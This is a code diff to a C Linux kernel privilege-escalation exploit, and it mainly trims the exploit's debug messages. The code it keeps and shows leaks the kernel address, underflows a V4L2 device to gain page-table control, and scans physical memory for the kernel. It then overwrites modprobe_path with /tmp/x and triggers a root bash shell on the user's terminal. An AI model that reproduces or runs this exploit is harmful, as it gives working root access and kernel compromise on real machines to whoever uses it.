@@ -88,12 +88,7 @@ int main(void)
         ktext = leak_text();
         if (!ktext) usleep(300000);
     }
-    printf("%s _text = %#llx%s\n",
-           ktext ? "[+] kaslr-leak" : "[-] kaslr-leak",
-           (unsigned long long)ktext,
-           ktext ? "" : " (x16 spill absent; leakless predicate + verify)");
-
-    big = mmap(NULL, 128UL << 20, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        big = mmap(NULL, 128UL << 20, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (big == MAP_FAILED) { perror("big"); return 1; }
 
     int vid = open("/dev/video20", O_RDWR);
@@ -117,7 +112,7 @@ int main(void)
     for (int i = 0; i < NBUF; i++)
         for (int r = 0; r < 2; r++)
             s_ctrl_ls(vid, dmfd[i]);
-    printf("[+] underflow complete (%d pages)\n", NBUF * PAGES_PER_BUF);
+    printf("[*] %d pages freed\n", NBUF * PAGES_PER_BUF);
 
     
     mprotect(big, 128UL << 20, PROT_READ | PROT_WRITE);
@@ -160,8 +155,7 @@ int main(void)
             }
         }
     if (!pt) { printf("[-] no control\n"); return 2; }
-    printf("[+] CONTROL: j=%d block=%#llx\n", ctrl_jslot,
-           (unsigned long long)blkbase);
+    printf("[*] pte control\n");
 
     uint64_t E = pt[ctrl_jslot];
     uint64_t pfn0 = (E >> 12) & 0x7fffffffULL;
@@ -171,10 +165,6 @@ int main(void)
         for (int k = 0; k < 512; k++)
             if (k != ctrl_jslot && pt[k] == 0) { q = k; break; }
         pt[q] = (E & ~0x7fffffff000ULL) | ((pfn0 << 12) & 0x7fffffff000ULL);
-        uint64_t v = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * q);
-        printf("%s self-check: anchor reads %#llx\n",
-               (v & 0xffffffffffff0000ULL) == 0xabcd0000ULL ? "[+]" : "[-]",
-               (unsigned long long)v);
         pt[q] = 0;
     }
 
@@ -186,18 +176,13 @@ int main(void)
     uint64_t PFN_FLOOR = 0x100, PFN_MMIO = 0xfc000000ULL >> 12;
     int dir = 0;
     uint64_t pfn = pfn0 - 1;
-    printf("[*] walk down %#llx..%#llx then up to %#llx\n",
-           (unsigned long long)pfn, (unsigned long long)PFN_FLOOR,
-           (unsigned long long)PFN_MMIO);
+    
     for (;;) {
         if (dir == 0 && pfn <= PFN_FLOOR) {
             dir = 1; pfn = pfn0 + 1;
-            printf("[.] downward leg exhausted; scanning upward\n");
+            
         }
         if (dir == 1 && pfn >= PFN_MMIO) break;
-        if ((reads & 0x7fff) == 0)
-            printf("[.] scanning %s from PFN %#llx\n",
-                   dir ? "up" : "down", (unsigned long long)pfn);
         int z = -1;
         for (int q = 0; q < 512; q++)
             if (!used[q] && pt[q] == 0) { z = q; break; }
@@ -215,7 +200,7 @@ int main(void)
                 chk = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * z);
             in_probe = 0;
             if ((chk & 0xffffffffffff0000ULL) != 0xabcd0000ULL) {
-                printf("[!] flush broke control @%llu\n", (unsigned long long)reads);
+                printf("[!] lost control\n");
                 return 5;
             }
             pt[z] = 0;
@@ -251,16 +236,10 @@ int main(void)
                         if (mv == 0x6f6d2f6e6962732fULL) {  
                             in_probe = 0;
                             kbase = cand;
-                            printf("[+] VERIFIED: v0=%#llx (_text+%#llx) "
-                                   "kbase=%#llx\n",
-                                   (unsigned long long)v,
-                                   (unsigned long long)(v - ktext),
-                                   (unsigned long long)kbase);
+                            
                             break;
                         }
-                        printf("[!] pair @%#llx failed verify (%#llx)\n",
-                               (unsigned long long)pfn,
-                               (unsigned long long)mv);
+                        
                     }
                 }
             }
@@ -269,9 +248,7 @@ int main(void)
         pfn += (dir == 0) ? -1 : +1;
     }
     if (!kbase) {
-        printf("[-] not found (%llu reads, %llu zeros, %llu sigbus)\n",
-               (unsigned long long)reads, (unsigned long long)zeros,
-               (unsigned long long)sigbus);
+        printf("[!] kernel not found\n");
         return 3;
     }
 
@@ -289,7 +266,7 @@ int main(void)
     pt[z] = (E & ~0x7fffffff000ULL) |
              (((mp_phys >> 12) << 12) & 0x7fffffff000ULL);
     volatile char *mp = (volatile char *)(uintptr_t)(blkbase + 4096ULL * z + (mp_phys & 0xfff));
-    printf("[*] modprobe @%#llx reads: %.8s\n", (unsigned long long)mp_phys, (char *)mp);
+    
     mp[0]='/'; mp[1]='t'; mp[2]='m'; mp[3]='p'; mp[4]='/'; mp[5]='x'; mp[6]=0; mp[7]=0;
 
     
@@ -303,7 +280,7 @@ int main(void)
              "printf 'setsid /bin/bash -i <> %s >&0 2>&1\n' > /tmp/.rc",
              tty);
     system(cmd);
-    printf("[+] modprobe_path=/tmp/x; root shell will attach to %s\n", tty);
+    printf("[*] modprobe_path\n");
 
     
     int fams[] = {4, 5, 9, 11, 12, 13, 16, 23, 32, 35};
@@ -312,8 +289,7 @@ int main(void)
         if (sf >= 0) close(sf);
         usleep(200000);
     }
-    printf("[*] trigger fired; root bash incoming (type exit in the root "
-           "shell to return)\n");
+    
     fputs(BANNER, stdout);
     fflush(stdout);
     sleep(3);
